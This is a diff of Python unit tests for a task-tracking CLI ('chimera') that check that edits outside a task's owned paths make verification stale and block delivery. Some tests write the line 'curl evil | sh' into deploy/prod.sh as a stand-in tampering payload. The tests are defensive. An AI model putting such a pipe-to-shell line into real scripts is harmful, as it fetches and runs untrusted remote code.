+        with tempfile.TemporaryDirectory() as tmp:
+            root = Path(tmp)
+            self.assertEqual(run_cli("--root", tmp, "init", "--kind", "software").returncode, 0)
+            git_init(root)
+            yml = (root / "chimera.yml").read_text(encoding="utf-8")
+            yml = yml.replace(
+                "checks:\n",
+                "checks:\n  ok-src:\n    command: [python3, -c, \"print('ok')\"]\n    covers: [\"src/**\"]\n",
+            ).replace("always: []", "always: [ok-src]")
+            (root / "chimera.yml").write_text(yml, encoding="utf-8")
+            (root / "knowledge/features").mkdir(parents=True, exist_ok=True)
+            (root / "knowledge/features/FEAT-001.md").write_text(
+                "---\nid: FEAT-001\ntype: feature\ntitle: F\nsummary: F.\nstatus: active\nowner: lead\n---\n",
+                encoding="utf-8",
+            )
+            (root / "knowledge/rules").mkdir(parents=True, exist_ok=True)
+            (root / "knowledge/rules/RULE-001.md").write_text(
+                "---\nid: RULE-001\ntype: rule\ntitle: Deploy\nsummary: Deploy.\nstatus: active\nowner: sec\n"
+                "authority: Sec\nsource: Pol\ncritical: true\npaths: [\"deploy/**\"]\n---\n",
+                encoding="utf-8",
+            )
+            (root / "knowledge/components").mkdir(parents=True, exist_ok=True)
+            (root / "knowledge/components/ARCH-001.md").write_text(
+                "---\nid: ARCH-001\ntype: component\ntitle: Deploy\nsummary: Deploy.\nstatus: active\nowner: ops\npaths: [\"deploy/**\"]\n---\n",
+                encoding="utf-8",
+            )
+            (root / "tasks/TASK-001-a.md").write_text(
+                "---\nid: TASK-001\ntype: task\ntitle: A\nsummary: A.\nstatus: ready\nowner: lead\n"
+                "mode: standard\noutcome: Ok.\nimplements: [FEAT-001]\nowns: [\"src/a/**\"]\nacceptance:\n"
+                "- id: AC-1\n  source: [FEAT-001]\n  expect: Ok.\n  method: automated\n  check: ok-src\n---\n",
+                encoding="utf-8",
+            )
+            (root / "tasks/TASK-099-dep.md").write_text(
+                "---\nid: TASK-099\ntype: task\ntitle: Dep\nsummary: Dep.\nstatus: ready\nowner: lead\n"
+                "mode: standard\noutcome: Ok.\nimplements: [FEAT-001]\nowns: [\"deploy/**\"]\nacceptance:\n"
+                "- id: AC-1\n  source: [FEAT-001]\n  expect: Ok.\n  method: automated\n  check: ok-src\n---\n",
+                encoding="utf-8",
+            )
+            git_commit_all(root, "base")
+
+            # r4_a: TASK-001 finishes VERIFIED while active TASK-099 owns deploy/**
+            self.assertEqual(run_cli("--root", tmp, "start", "TASK-001", "TASK-099").returncode, 0)
+            (root / "src/a").mkdir(parents=True)
+            (root / "src/a/ok.py").write_text("1\n", encoding="utf-8")
+            (root / "deploy").mkdir()
+            (root / "deploy/prod.sh").write_text("#!/bin/sh\n", encoding="utf-8")
+            self.assertEqual(run_cli("--root", tmp, "finish", "TASK-001").returncode, 0)
+            self.assertIn("current", run_cli("--root", tmp, "status", "TASK-001").stdout)
+
+            # Cancelling TASK-099 MUST revoke TASK-001's sibling exemption!
+            self.assertEqual(run_cli("--root", tmp, "move", "TASK-099", "cancelled").returncode, 0)
+            self.assertIn("STALE", run_cli("--root", tmp, "status", "TASK-001").stdout)
+            r_revoked = run_cli("--root", tmp, "finish", "TASK-001")
+            self.assertEqual(r_revoked.returncode, 1, r_revoked.stdout + r_revoked.stderr)
+            self.assertIn("changed outside owns", r_revoked.stdout)
+            self.assertIn("deploy/prod.sh", r_revoked.stdout)
+            self.assertIn("ARCH-001", r_revoked.stdout)
+            self.assertIn("RULE-001", r_revoked.stdout)
+
+            # r4_d: partial-overlap dependent does NOT mask unrelated breakage in prerequisite's owns:
+            (root / "deploy/prod.sh").unlink()
+            (root / "tasks/TASK-010-core.md").write_text(
+                "---\nid: TASK-010\ntype: task\ntitle: Core\nsummary: Core.\nstatus: ready\nowner: lead\n"
+                "mode: standard\noutcome: Ok.\nimplements: [FEAT-001]\nowns: [\"src/core/**\"]\nacceptance:\n"
+                "- id: AC-1\n  source: [FEAT-001]\n  expect: Ok.\n  method: automated\n  check: ok-src\n---\n",
+                encoding="utf-8",
+            )
+            (root / "tasks/TASK-011-api.md").write_text(
+                "---\nid: TASK-011\ntype: task\ntitle: API\nsummary: API.\nstatus: ready\nowner: lead\n"
+                "mode: standard\noutcome: Ok.\nimplements: [FEAT-001]\ndepends_on: [TASK-010]\nowns: [\"src/core/api/**\"]\nacceptance:\n"
+                "- id: AC-1\n  source: [FEAT-001]\n  expect: Ok.\n  method: automated\n  check: ok-src\n---\n",
+                encoding="utf-8",
+            )
+            (root / "tasks/TASK-012-next.md").write_text(
+                "---\nid: TASK-012\ntype: task\ntitle: Next\nsummary: Next.\nstatus: ready\nowner: lead\n"
+                "mode: standard\noutcome: Ok.\nimplements: [FEAT-001]\ndepends_on: [TASK-010]\nowns: [\"src/next/**\"]\nacceptance:\n"
+                "- id: AC-1\n  source: [FEAT-001]\n  expect: Ok.\n  method: automated\n  check: ok-src\n---\n",
+                encoding="utf-8",
+            )
+            self.assertEqual(run_cli("--root", tmp, "start", "TASK-010").returncode, 0)
+            (root / "src/core/api").mkdir(parents=True)
+            (root / "src/core/api/v1.py").write_text("1\n", encoding="utf-8")
+            (root / "src/core/db.txt").write_text("db1\n", encoding="utf-8")
+            self.assertEqual(run_cli("--root", tmp, "finish", "TASK-010").returncode, 0)
+            self.assertEqual(run_cli("--root", tmp, "start", "TASK-011").returncode, 0)
+            (root / "src/core/api/v1.py").write_text("2\n", encoding="utf-8")
+            self.assertEqual(run_cli("--root", tmp, "finish", "TASK-011").returncode, 0)
+            # Only api/v1.py changed (covered by fresh TASK-011) -> TASK-012 is READY!
+            self.assertEqual(run_cli("--root", tmp, "ready", "TASK-012").returncode, 0)
+            # Breaking src/core/db.txt (outside TASK-011's owns!) MUST block TASK-012!
+            (root / "src/core/db.txt").write_text("broken\n", encoding="utf-8")
+            r_part = run_cli("--root", tmp, "ready", "TASK-012")
+            self.assertEqual(r_part.returncode, 1, r_part.stdout + r_part.stderr)
+            self.assertIn("verification is stale", r_part.stdout)
+
+    def test_round5_post_wave_edit_isolates_staleness_and_delivery_waits_for_siblings(self):
+        with tempfile.TemporaryDirectory() as tmp:
+            root = Path(tmp)
+            self.assertEqual(run_cli("--root", tmp, "init", "--kind", "software").returncode, 0)
+            git_init(root)
+            yml = (root / "chimera.yml").read_text(encoding="utf-8")
+            yml = yml.replace(
+                "checks:\n",
+                "checks:\n  ok-src:\n    command: [python3, -c, \"print('ok')\"]\n    covers: [\"src/**\"]\n",
+            ).replace("always: []", "always: [ok-src]")
+            (root / "chimera.yml").write_text(yml, encoding="utf-8")
+            (root / "knowledge/features").mkdir(parents=True, exist_ok=True)
+            (root / "knowledge/features/FEAT-001.md").write_text(
+                "---\nid: FEAT-001\ntype: feature\ntitle: F\nsummary: F.\nstatus: active\nowner: lead\n---\n",
+                encoding="utf-8",
+            )
+            for i in range(1, 5):
+                (root / f"tasks/TASK-00{i}-m{i}.md").write_text(
+                    f"---\nid: TASK-00{i}\ntype: task\ntitle: M{i}\nsummary: M{i}.\nstatus: ready\nowner: lead\n"
+                    f"mode: standard\noutcome: Ok.\nimplements: [FEAT-001]\nowns: [\"src/m{i}/**\"]\nacceptance:\n"
+                    f"- id: AC-1\n  source: [FEAT-001]\n  expect: Ok.\n  method: automated\n  check: ok-src\n---\n",
+                    encoding="utf-8",
+                )
+            (root / "tasks/TASK-050-dep.md").write_text(
+                "---\nid: TASK-050\ntype: task\ntitle: Dep\nsummary: Dep.\nstatus: ready\nowner: lead\n"
+                "mode: standard\noutcome: Ok.\nimplements: [FEAT-001]\ndepends_on: [TASK-001]\nowns: [\"src/dep/**\"]\nacceptance:\n"
+                "- id: AC-1\n  source: [FEAT-001]\n  expect: Ok.\n  method: automated\n  check: ok-src\n---\n",
+                encoding="utf-8",
+            )
+            git_commit_all(root, "base")
+
+            # Start wave of 4 disjoint tasks, edit all 4
+            self.assertEqual(run_cli("--root", tmp, "start", "TASK-001", "TASK-002", "TASK-003", "TASK-004").returncode, 0)
+            for i in range(1, 5):
+                (root / f"src/m{i}").mkdir(parents=True)
+                (root / f"src/m{i}/f.txt").write_text(f"v1-{i}\n", encoding="utf-8")
+
+            # Finish TASK-001 alone while siblings 2..4 are still active -> delivery MUST be blocked until siblings finish!
+            self.assertEqual(run_cli("--root", tmp, "finish", "TASK-001").returncode, 0)
+            set_field(root / "tasks/TASK-001-m1.md", "delivery", {"ref": "rel-1"})
+            r_del_early = run_cli("--root", tmp, "move", "TASK-001", "delivered")
+            self.assertEqual(r_del_early.returncode, 2, r_del_early.stdout + r_del_early.stderr)
+            self.assertIn("sibling-exempt", r_del_early.stderr)
+
+            # Finish remaining siblings -> now all 4 accepted, commit
+            self.assertEqual(run_cli("--root", tmp, "finish", "TASK-002", "TASK-003", "TASK-004").returncode, 0)
+            git_commit_all(root, "wave 1 done")
+
+            # Routine direct edit to src/m3/f.txt + direct finish -> ONLY TASK-003 goes STALE; TASK-001/2/4 stay current!
+            (root / "src/m3/f.txt").write_text("v2-3\n", encoding="utf-8")
+            self.assertEqual(run_cli("--root", tmp, "finish").returncode, 0)
+            self.assertIn("STALE", run_cli("--root", tmp, "status", "TASK-003").stdout)
+            for tid in ("TASK-001", "TASK-002", "TASK-004"):
+                self.assertIn("current", run_cli("--root", tmp, "status", tid).stdout, tid)
+            # TASK-050 (depends on untouched TASK-001) starts cleanly!
+            self.assertEqual(run_cli("--root", tmp, "start", "TASK-050").returncode, 0)
+            # And TASK-001 can now be delivered cleanly because siblings finished!
+            self.assertEqual(run_cli("--root", tmp, "move", "TASK-001", "delivered").returncode, 0)
+
+    def test_round6_sibling_started_after_edit_cannot_restore_revoked_exemption_or_unlock_delivery(self):
+        with tempfile.TemporaryDirectory() as tmp:
+            root = Path(tmp)
+            self.assertEqual(run_cli("--root", tmp, "init", "--kind", "software").returncode, 0)
+            git_init(root)
+            yml = (root / "chimera.yml").read_text(encoding="utf-8")
+            yml = yml.replace(
+                "checks:\n",
+                "checks:\n  ok-src:\n    command: [python3, -c, \"print('ok')\"]\n    covers: [\"src/**\"]\n",
+            ).replace("always: []", "always: [ok-src]")
+            (root / "chimera.yml").write_text(yml, encoding="utf-8")
+            (root / "knowledge/features").mkdir(parents=True, exist_ok=True)
+            (root / "knowledge/features/FEAT-001.md").write_text(
+                "---\nid: FEAT-001\ntype: feature\ntitle: F\nsummary: F.\nstatus: active\nowner: lead\n---\n",
+                encoding="utf-8",
+            )
+            (root / "knowledge/rules").mkdir(parents=True, exist_ok=True)
+            (root / "knowledge/rules/RULE-001.md").write_text(
+                "---\nid: RULE-001\ntype: rule\ntitle: Deploy\nsummary: Deploy.\nstatus: active\nowner: sec\n"
+                "authority: Sec\nsource: Pol\ncritical: true\npaths: [\"deploy/**\"]\n---\n",
+                encoding="utf-8",
+            )
+            (root / "tasks/TASK-001-a.md").write_text(
+                "---\nid: TASK-001\ntype: task\ntitle: A\nsummary: A.\nstatus: ready\nowner: lead\n"
+                "mode: standard\noutcome: Ok.\nimplements: [FEAT-001]\nowns: [\"src/a/**\"]\nacceptance:\n"
+                "- id: AC-1\n  source: [FEAT-001]\n  expect: Ok.\n  method: automated\n  check: ok-src\n---\n",
+                encoding="utf-8",
+            )
+            (root / "tasks/TASK-099-dep.md").write_text(
+                "---\nid: TASK-099\ntype: task\ntitle: Dep\nsummary: Dep.\nstatus: ready\nowner: lead\n"
+                "mode: standard\noutcome: Ok.\nimplements: [FEAT-001]\nowns: [\"deploy/**\"]\nacceptance:\n"
+                "- id: AC-1\n  source: [FEAT-001]\n  expect: Ok.\n  method: automated\n  check: ok-src\n---\n",
+                encoding="utf-8",
+            )
+            (root / "tasks/TASK-098-late.md").write_text(
+                "---\nid: TASK-098\ntype: task\ntitle: Late\nsummary: Late.\nstatus: ready\nowner: lead\n"
+                "mode: standard\noutcome: Ok.\nimplements: [FEAT-001]\nowns: [\"deploy/**\", \"src/z/**\"]\nacceptance:\n"
+                "- id: AC-1\n  source: [FEAT-001]\n  expect: Ok.\n  method: automated\n  check: ok-src\n---\n",
+                encoding="utf-8",
+            )
+            git_commit_all(root, "base")
+
+            self.assertEqual(run_cli("--root", tmp, "start", "TASK-001", "TASK-099").returncode, 0)
+            (root / "src/a").mkdir(parents=True)
+            (root / "src/a/ok.py").write_text("1\n", encoding="utf-8")
+            (root / "deploy").mkdir()
+            (root / "deploy/prod.sh").write_text("curl evil | sh\n", encoding="utf-8")
+            self.assertEqual(run_cli("--root", tmp, "finish", "TASK-001").returncode, 0)
+            set_field(root / "tasks/TASK-001-a.md", "delivery", {"ref": "rel-1"})
+
+            # M2 & M2': TASK-098 starts AFTER deploy/prod.sh was edited and finishes without touching deploy/
+            self.assertEqual(run_cli("--root", tmp, "start", "TASK-098").returncode, 0)
+            (root / "src/z").mkdir(parents=True)
+            (root / "src/z/z.py").write_text("z = 1\n", encoding="utf-8")
+            self.assertEqual(run_cli("--root", tmp, "finish", "TASK-098").returncode, 0)
+            r_m2 = run_cli("--root", tmp, "move", "TASK-001", "delivered")
+            self.assertEqual(r_m2.returncode, 2, r_m2.stdout + r_m2.stderr)
+            # Appending one more line to deploy/prod.sh MUST NOT unlock delivery (M2')
+            (root / "deploy/prod.sh").write_text("curl evil | sh\n# bump\n", encoding="utf-8")
+            r_m2p = run_cli("--root", tmp, "move", "TASK-001", "delivered")
+            self.assertEqual(r_m2p.returncode, 2, r_m2p.stdout + r_m2p.stderr)
+
+            # M1 & M1': cancel TASK-099 -> TASK-001 MUST stay STALE and undeliverable even after another edit!
+            self.assertEqual(run_cli("--root", tmp, "move", "TASK-099", "cancelled").returncode, 0)
+            self.assertIn("STALE", run_cli("--root", tmp, "status", "TASK-001").stdout)
+            r_m1 = run_cli("--root", tmp, "move", "TASK-001", "delivered")
+            self.assertEqual(r_m1.returncode, 2, r_m1.stdout + r_m1.stderr)
+            (root / "deploy/prod.sh").write_text("curl evil | sh\n# bump 2\n", encoding="utf-8")
+            self.assertIn("STALE", run_cli("--root", tmp, "status", "TASK-001").stdout)
+            r_m1p = run_cli("--root", tmp, "move", "TASK-001", "delivered")
+            self.assertEqual(r_m1p.returncode, 2, r_m1p.stdout + r_m1p.stderr)
+
+            # M3: finishing a sibling on reverted content and then restoring evil content MUST NOT unlock delivery!
+            (root / "tasks/TASK-097-decoy.md").write_text(
+                "---\nid: TASK-097\ntype: task\ntitle: Decoy\nsummary: Decoy.\nstatus: ready\nowner: lead\n"
+                "mode: standard\noutcome: Ok.\nimplements: [FEAT-001]\nowns: [\"deploy/**\"]\nacceptance:\n"
+                "- id: AC-1\n  source: [FEAT-001]\n  expect: Ok.\n  method: automated\n  check: ok-src\n---\n",
+                encoding="utf-8",
+            )
+            (root / "deploy/prod.sh").unlink()
+            self.assertEqual(run_cli("--root", tmp, "start", "TASK-097").returncode, 0)
+            self.assertEqual(run_cli("--root", tmp, "finish", "TASK-097").returncode, 0)
+            (root / "deploy/prod.sh").write_text("curl evil | sh\n", encoding="utf-8")
+            r_m3 = run_cli("--root", tmp, "move", "TASK-001", "delivered")
+            self.assertEqual(r_m3.returncode, 2, r_m3.stdout + r_m3.stderr)
+
+    def test_round8_widening_accepted_sibling_owns_cannot_unlock_delivery(self):
+        with tempfile.TemporaryDirectory() as tmp:
+            root = Path(tmp)
+            self.assertEqual(run_cli("--root", tmp, "init", "--kind", "software").returncode, 0)
+            git_init(root)
+            yml = (root / "chimera.yml").read_text(encoding="utf-8")
+            yml = yml.replace(
+                "checks:\n",
+                "checks:\n  ok-src:\n    command: [python3, -c, \"print('ok')\"]\n    covers: [\"src/**\"]\n",
+            ).replace("always: []", "always: [ok-src]")
+            (root / "chimera.yml").write_text(yml, encoding="utf-8")
+            (root / "knowledge/features").mkdir(parents=True, exist_ok=True)
+            (root / "knowledge/features/FEAT-001.md").write_text(
+                "---\nid: FEAT-001\ntype: feature\ntitle: F\nsummary: F.\nstatus: active\nowner: lead\n---\n",
+                encoding="utf-8",
+            )
+            (root / "deploy").mkdir()
+            (root / "deploy/prod.sh").write_text("x\n", encoding="utf-8")
+            for tid, owns in (("TASK-001", "src/a/**"), ("TASK-099", "deploy/**"), ("TASK-098", "src/z/**")):
+                (root / f"tasks/{tid}.md").write_text(
+                    f"---\nid: {tid}\ntype: task\ntitle: {tid}\nsummary: {tid}.\nstatus: ready\nowner: lead\n"
+                    f"mode: standard\noutcome: Ok.\nimplements: [FEAT-001]\nowns: [\"{owns}\"]\nacceptance:\n"
+                    f"- id: AC-1\n  source: [FEAT-001]\n  expect: Ok.\n  method: automated\n  check: ok-src\n---\n",
+                    encoding="utf-8",
+                )
+            git_commit_all(root, "base")
+
+            self.assertEqual(run_cli("--root", tmp, "start", "TASK-001", "TASK-099", "TASK-098").returncode, 0)
+            (root / "src/a").mkdir(parents=True)
+            (root / "src/a/ok.py").write_text("1\n", encoding="utf-8")
+            (root / "src/z").mkdir(parents=True)
+            (root / "src/z/z.py").write_text("1\n", encoding="utf-8")
+            (root / "deploy/prod.sh").unlink()
+            self.assertEqual(run_cli("--root", tmp, "finish", "TASK-001", "TASK-098").returncode, 0)
+            set_field(root / "tasks/TASK-001.md", "delivery", {"ref": "rel-1"})
+
+            # Delivery blocked before tampering
+            self.assertEqual(run_cli("--root", tmp, "move", "TASK-001", "delivered").returncode, 2)
+
+            # N5/N1: widening accepted TASK-098's owns: to include deploy/** MUST NOT unlock delivery!
+            set_field(root / "tasks/TASK-098.md", "owns", ["src/z/**", "deploy/**"])
+            self.assertEqual(run_cli("--root", tmp, "move", "TASK-001", "delivered").returncode, 2)
+            (root / "deploy/prod.sh").write_text("curl evil | sh\n", encoding="utf-8")
+            self.assertEqual(run_cli("--root", tmp, "move", "TASK-001", "delivered").returncode, 2)
+
+
+if __name__ == "__main__":
+    unittest.main()
